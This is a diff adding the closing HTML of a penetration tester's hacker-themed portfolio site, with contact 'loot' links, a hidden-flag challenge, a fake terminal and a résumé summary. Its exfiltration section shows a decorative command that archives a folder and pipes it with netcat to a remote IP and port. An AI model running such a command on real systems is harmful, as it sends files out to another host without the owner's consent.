+              <p class="dps-extra"><span class="ps">+</span> OpenWrt on a Raspberry Pi as a Wi-Fi repeater <span class="ps">+</span> Windows Server Active Directory lab for user and group provisioning</p>
+            </div>
+          </article>
+
+          <article class="community panel corners wide">
+            <p class="kicker">community</p>
+            <ul class="comm">
+              <li><span>2026</span>Speaker, "Think Like a Hacker", MVM Education Campus</li>
+              <li><span>2025–26</span>Hack The Box Mumbai community meetups</li>
+              <li><span>2025</span>ISRO hackathon, hosted by Hack2skill</li>
+              <li><span>2024–25</span>Advent of Cyber, both years, 2025 solutions published on GitHub</li>
+            </ul>
+          </article>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================================================================ 06 EXFIL -->
+    <section class="sec" id="exfil" data-phase="6">
+      <div class="wrap">
+        <header class="sec-head">
+          <p class="sec-tag"><b>06</b><span>exfiltration</span><code>$ tar czf loot.tgz ~/contact</code></p>
+          <h2 data-scramble>Take what you came for.</h2>
+          <p class="sec-lead">Hiring for a penetration tester, VAPT or red team role? Mumbai or remote. Here's everything you need to reach me.</p>
+        </header>
+
+        <div class="exfil-bar" id="exfil-bar" aria-hidden="true">
+          <p class="xb-cmd"><span class="ps">$</span> tar czf - ~/contact | nc 10.10.14.7 4444</p>
+          <div class="xb-track"><span id="xb-fill"></span></div>
+          <p class="xb-stat"><span id="xb-pct">0%</span><span id="xb-msg">exfiltrating loot.tgz</span></p>
+        </div>
+        <div class="loot">
+          <div class="loot-mail panel corners">
+            <p class="kicker">loot/email.enc</p>
+            <p class="cipher" id="mail-cipher" aria-live="polite">0a1418160004505d405f54465856210e5c525a5b4316020f</p>
+            <div class="loot-actions">
+              <button type="button" class="btn btn-primary" id="mail-decrypt">Decrypt</button>
+              <button type="button" class="btn" id="mail-copy" hidden>Copy</button>
+            </div>
+            <p class="small dim">Encrypted so scrapers don't get it. You're not a scraper.</p>
+          </div>
+          <a class="loot-item panel" href="assets/Ansh_Gautam_Resume.pdf" target="_blank" rel="noopener">
+            <span class="kicker">loot/report.pdf</span><b>Resume</b><span class="dim">2 pages · PDF</span>
+          </a>
+          <a class="loot-item panel" href="https://www.linkedin.com/in/ansh-gautam10110/" target="_blank" rel="noopener me">
+            <span class="kicker">loot/linkedin</span><b>LinkedIn</b><span class="dim">/in/ansh-gautam10110</span>
+          </a>
+          <a class="loot-item panel" href="https://github.com/Ansh-Gautam-1337" target="_blank" rel="noopener me">
+            <span class="kicker">loot/github</span><b>GitHub</b><span class="dim">Ansh-Gautam-1337</span>
+          </a>
+          <a class="loot-item panel" href="https://tryhackme.com/p/AnshGautam" target="_blank" rel="noopener me">
+            <span class="kicker">loot/tryhackme</span><b>TryHackMe</b><span class="dim">top 6% globally</span>
+          </a>
+        </div>
+
+        <div class="ctf-callout panel corners" id="ctf-callout">
+          <div>
+            <p class="kicker">still here?</p>
+            <h3>There are five flags hidden on this site. <span id="ctf-count">You've found 0.</span></h3>
+            <p class="dim">Nothing here needs a scanner or brute force. Just the instincts you'd use on a real engagement. Format: <code>ansh{...}</code></p>
+          </div>
+          <div class="ctf-actions">
+            <button type="button" class="btn btn-primary" id="ctf-shell">Open the shell</button>
+            <button type="button" class="btn" id="ctf-hint">Give me a hint</button>
+          </div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="foot">
+    <div class="wrap foot-inner">
+      <p>© 2026 Ansh Gautam · Mumbai</p>
+      <p class="dim">No frameworks. No trackers. One cookie, and you shouldn't trust it.</p>
+      <p class="dim"><a href=".well-known/security.txt">security.txt</a> · <a href="humans.txt">humans.txt</a> · press <kbd>`</kbd> for a shell</p>
+    </div>
+  </footer>
+
+  <!-- ================================================================ TERMINAL -->
+  <div class="term" id="term" role="dialog" aria-modal="false" aria-label="Terminal" hidden>
+    <div class="term-top">
+      <span class="term-title" id="term-title">ansh@gautam: ~</span>
+      <span class="term-hint dim">type <b>help</b> · <kbd>Tab</kbd> completes · <kbd>Esc</kbd> closes</span>
+      <button type="button" class="term-x" id="term-close" aria-label="Close terminal">×</button>
+    </div>
+    <div class="term-body" id="term-body">
+      <div class="term-out" id="term-out" aria-live="polite"></div>
+      <div class="term-line">
+        <div class="term-prompt" id="term-prompt"></div>
+        <div class="term-in-row">
+          <span class="term-ps2" id="term-ps2"></span>
+          <label class="sr" for="term-in">command</label>
+          <input id="term-in" type="text" spellcheck="false" autocomplete="off" autocapitalize="off" autocorrect="off" enterkeyhint="send">
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ================================================================ TL;DR -->
+  <div class="modal" id="tldr" role="dialog" aria-modal="true" aria-labelledby="tldr-title" hidden>
+    <div class="modal-card panel corners">
+      <button type="button" class="modal-x" data-close aria-label="Close">×</button>
+      <p class="kicker">the 30-second version</p>
+      <h2 id="tldr-title">Ansh Gautam</h2>
+      <p class="tldr-role">Penetration Tester (VAPT) · Mumbai, India · open to remote</p>
+      <ul class="tldr-list">
+        <li>M.Sc. Cybersecurity student, University of Mumbai, CGPA 8.50</li>
+        <li>TryHackMe top 6% globally, 67 hands-on labs</li>
+        <li>Published research on preventing WAF bypass (IJAMRED, 2025)</li>
+        <li>CAAPT: Certified Android Application Penetration Tester</li>
+        <li>Assistant Professor teaching cybersecurity, Linux and networking</li>
+        <li>Burp Suite, Nmap, Metasploit, sqlmap, ffuf, Nessus, Hashcat, Wireshark</li>
+      </ul>
+      <p class="tldr-seek">Looking for a <b>Penetration Tester / VAPT</b> role.</p>
+      <div class="tldr-actions">
+        <a class="btn btn-primary" id="tldr-mail" href="#">Email Ansh</a>
+        <a class="btn" href="assets/Ansh_Gautam_Resume.pdf" target="_blank" rel="noopener">Resume (PDF)</a>
+        <a class="btn" href="https://www.linkedin.com/in/ansh-gautam10110/" target="_blank" rel="noopener">LinkedIn</a>
+      </div>
+    </div>
+  </div>
+
+  <!-- ================================================================ ROOTED -->
+  <div class="modal" id="rooted" role="dialog" aria-modal="true" aria-labelledby="rooted-title" hidden>
+    <div class="modal-card panel corners rooted-card">
+      <button type="button" class="modal-x" data-close aria-label="Close">×</button>
+      <pre class="rooted-art" aria-hidden="true">
+ ____   ___   ___ _____ _____ ____
+|  _ \ / _ \ / _ \_   _| ____|  _ \
+| |_) | | | | | | || | |  _| | | | |
+|  _ &lt;| |_| | |_| || | | |___| |_| |
+|_| \_\\___/ \___/ |_| |_____|____/</pre>
+      <h2 id="rooted-title">5/5 flags. <span id="rooted-time"></span></h2>
+      <p>View source, robots.txt, a cookie you shouldn't trust, RFC 9116 and a GTFOBins privesc. You'd fit in on any red team. So would I.</p>
+      <div class="tldr-actions">
+        <a class="btn btn-primary" id="rooted-share" href="#" target="_blank" rel="noopener">Share on LinkedIn</a>
+        <a class="btn" id="rooted-tell" href="#">Tell Ansh you did it</a>
+      </div>
+    </div>
+  </div>
+
+  <div class="toasts" id="toasts" aria-live="assertive"></div>
+
+  <noscript><p class="noscript">JavaScript is off. Respect. Everything important on this page is readable without it; the shell, the labs and the flags need it.</p></noscript>
+</body>
+</html>
